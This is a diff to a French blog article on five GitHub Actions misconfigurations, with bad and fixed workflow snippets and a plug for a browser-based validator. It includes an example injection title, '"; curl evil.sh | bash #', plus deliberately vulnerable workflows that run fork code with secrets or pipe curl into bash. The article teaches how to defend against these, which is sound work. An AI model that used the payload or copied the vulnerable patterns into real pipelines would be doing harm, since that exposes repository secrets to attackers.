@@ -2,6 +2,7 @@
 title: "Sécurité GitHub Actions : ce que les linters ne voient pas"
 description: "Les validateurs YAML repèrent la syntaxe, pas l'exposition. Cinq mauvaises configurations GitHub Actions à fort impact, avec le mauvais schéma et le correctif."
 pubDate: 2026-05-06
+updatedDate: 2027-01-02
 tags: ["github-actions", "security", "ci-cd"]
 lang: fr
 translationOf: "github-actions-security-misconfigurations"
@@ -11,11 +12,11 @@ translationOf: "github-actions-security-misconfigurations"
 
 Un linter YAML vous indiquera quand votre workflow ne pourra pas être analysé. Il ne vous dira pas quand votre workflow confie un token en écriture à la pull request d'un fork, ou exécute comme code shell un nom de branche contrôlé par un attaquant. Ces bugs sont syntaxiquement parfaits — ils passent chaque vérification de schéma, s'exécutent au vert du premier coup, et élargissent discrètement votre surface d'attaque jusqu'à ce que quelqu'un s'en aperçoive.
 
-GitHub Actions est particulièrement exposé parce que les workflows sont du code qui s'exécute à chaque push, souvent avec des secrets dans sa portée et un token capable d'écrire dans le dépôt. Les erreurs ci-dessous sont celles qui transforment un pipeline CI de routine en incident de chaîne d'approvisionnement. Aucune d'elles n'est détectée par la seule passe syntaxique d'`actionlint`, et toutes les cinq sont assez courantes pour apparaître chaque semaine dans de vrais dépôts publics.
+GitHub Actions est particulièrement exposé parce que les workflows sont du code qui s'exécute à chaque push, souvent avec des secrets dans sa portée et un token capable d'écrire dans le dépôt. Les erreurs ci-dessous sont celles qui transforment un pipeline CI de routine en incident de chaîne d'approvisionnement. `actionlint` en détecte une, [l'injection de script](https://github.com/rhysd/actionlint/blob/main/docs/checks.md#untrusted-inputs), et laisse passer les quatre autres. Toutes les cinq sont assez courantes pour apparaître chaque semaine dans de vrais dépôts publics.
 
 ## 1. `pull_request_target` qui récupère du code non fiable
 
-Le déclencheur `pull_request_target` s'exécute avec **les secrets du dépôt de base et un token en lecture/écriture**, mais il récupère par défaut la branche *cible* — ce qui le rend utile pour étiqueter des PR ou publier des commentaires depuis des forks. Le piège consiste à récupérer le head de la PR puis à l'*exécuter*. Cela exécute du code contrôlé par un attaquant avec vos secrets dans la portée.
+Le déclencheur `pull_request_target` s'exécute avec **les secrets du dépôt de base et un token en lecture/écriture**, mais [il prend le workflow et le checkout par défaut dans la branche *par défaut* du dépôt de base](https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target) — ce qui le rend utile pour étiqueter des PR ou publier des commentaires depuis des forks. GitHub [bloque désormais ce déclencheur par défaut dans les dépôts publics concernés](https://github.blog/changelog/2026-12-02-github-actions-will-block-pull-request-target-by-default-in-affected-public-repo/), et [les versions actuelles d'`actions/checkout` refusent le code d'un fork](https://github.blog/changelog/2026-06-18-safer-pull_request_target-defaults-for-github-actions-checkout/) sauf si vous définissez `allow-unsafe-pr-checkout: true`. Les dépôts privés, les workflows épinglés à un checkout plus ancien et ceux qui ont désactivé la protection restent exposés. Le piège consiste à récupérer le head de la PR puis à l'*exécuter*. Cela exécute du code contrôlé par un attaquant avec vos secrets dans la portée.
 
 ```yaml
 # BAD — runs fork code with repo secrets and a write token
@@ -39,7 +40,7 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4   # checks out PR head safely, unprivileged
+      - uses: actions/checkout@v4   # checks out the PR’s merge commit, unprivileged
       - run: npm ci && npm run build
 ```
 
@@ -54,7 +55,8 @@ Tout ce qu'un utilisateur peut saisir — un titre de PR, un nom de branche, le 
 ```yaml
 # BAD — PR title is spliced straight into the shell
 - name: Greet
-  run: echo "Building PR: ${{ github.event.pull_request.title }}"
+  run: |
+    echo "Building PR: ${{ github.event.pull_request.title }}"
 ```
 
 Une PR intitulée `"; curl evil.sh | bash #` transforme ce simple `echo` en deux commandes. Le correctif consiste à faire transiter la valeur non fiable par une variable d'environnement. Les variables définies dans `env:` ne sont pas interpolées par le runner — le shell les reçoit comme des données, et les protéger par des guillemets les maintient inertes.
@@ -64,7 +66,8 @@ Une PR intitulée `"; curl evil.sh | bash #` transforme ce simple `echo` en deux
 - name: Greet
   env:
     PR_TITLE: ${{ github.event.pull_request.title }}
-  run: echo "Building PR: $PR_TITLE"
+  run: |
+    echo "Building PR: $PR_TITLE"
 ```
 
 Pourquoi c'est important : c'est l'escalade de privilèges la plus facile en CI et elle ne nécessite aucun déclencheur particulier — tout workflow qui affiche du texte fourni par l'utilisateur est un candidat. L'indirection via `env:` coûte deux lignes et referme complètement la faille.
@@ -82,10 +85,10 @@ Pourquoi c'est important : c'est l'escalade de privilèges la plus facile en CI 
 
 ```yaml
 # FIXED — immutable, auditable pin
-- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v44.5.7
+- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v45.0.9
 ```
 
-Pourquoi c'est important : la compromission de `tj-actions/changed-files` en mars 2024 — où un commit malveillant a été poussé derrière des tags existants et a divulgué les secrets de milliers de dépôts — n'a touché que les workflows épinglés à des tags. Les consommateurs épinglés par SHA sont restés intacts.
+Pourquoi c'est important : la compromission de `tj-actions/changed-files` en mars 2025 ([CVE-2025-30066](https://github.com/advisories/GHSA-mrrh-fwg8-r2c3)) — où un commit malveillant a été poussé derrière des tags existants et a exposé des secrets dans les logs des dépôts touchés — n'a touché que les workflows épinglés à des tags. Les consommateurs épinglés par SHA sont restés intacts.
 
 ## 4. Permissions `GITHUB_TOKEN` trop larges
 
@@ -136,13 +139,13 @@ Faire passer un script distant directement dans un shell exécute tout ce que ce
 - run: curl -sSL https://example.com/install.sh | bash
 ```
 
-Épinglez l'installateur à une version connue et vérifiez sa somme de contrôle avant de l'exécuter — ou, mieux encore, utilisez une action de configuration vérifiée et épinglée par SHA qui fait déjà cela. L'objectif est de faire de « quel code s'est exécuté » un fait que vous pouvez reconstituer après coup.
+Épinglez l'installateur à une version connue et vérifiez sa somme de contrôle avant de l'exécuter — ou, mieux encore, utilisez une action de configuration vérifiée et épinglée par SHA qui fait déjà cela. Utilisez SHA-256 pour cela, car [MD5 n'est plus sûr face à un fichier fabriqué pour correspondre](https://www.rfc-editor.org/rfc/rfc6151#section-2). L'objectif est de faire de « quel code s'est exécuté » un fait que vous pouvez reconstituer après coup.
 
 ```yaml
 # FIXED — download, verify, then run
 - run: |
     curl -fsSL -o install.sh https://example.com/v1.2.3/install.sh
-    echo "9b74c9897bac770ffc029102a200c5de  install.sh" | md5sum -c -
+    echo "<sha256 from the release page>  install.sh" | sha256sum -c -
     bash install.sh
 ```
 
@@ -152,8 +155,8 @@ Pourquoi c'est important : `curl | bash` est une dépendance non signée et non 
 
 Chacune de ces erreurs passe une vérification de schéma YAML, et c'est pourquoi un linter syntaxique les ignore complètement. Ce sont des problèmes d'accessibilité et de confiance, pas des problèmes d'analyse — et c'est précisément ce que la revue est censée détecter, mais que l'on attrape rarement d'un simple coup d'œil.
 
-Le **GitHub Actions Validator** vérifie les cinq, côté client, dès que vous collez un workflow : il signale les checkouts de `pull_request_target` sur des refs non fiables, l'interpolation de `${{ }}` dans les étapes `run:`, les actions tierces non épinglées, les `permissions:` manquantes ou trop larges, et les invocations `curl | bash` — aux côtés des erreurs YAML ordinaires. Rien n'est téléversé ; votre workflow ne quitte jamais le navigateur.
+Le **GitHub Actions Validator** vérifie les cinq, côté client, dès que vous collez un workflow : il signale les checkouts de `pull_request_target` sur des refs non fiables, l'interpolation de `${{ }}` dans les étapes `run:`, les actions tierces non épinglées, les `permissions:` manquantes ou trop larges, et les invocations `curl | bash` — aux côtés des erreurs YAML ordinaires. Il trouve aussi les clés fausses, les noms de runner erronés, les versions d'action manquantes, les contextes et étapes inconnus, et les fuseaux horaires qui n'existent pas. Rien n'est téléversé ; votre workflow ne quitte jamais le navigateur.
 
-Si vous avez déjà livré un workflow en espérant qu'il était sûr, c'est l'étape qui vous en assure.
+Si vous avez déjà livré un workflow en espérant qu'il était sûr, c'est la première vérification à lancer.
 
 [Essayez le GitHub Actions Validator →](/github-actions-validator/)
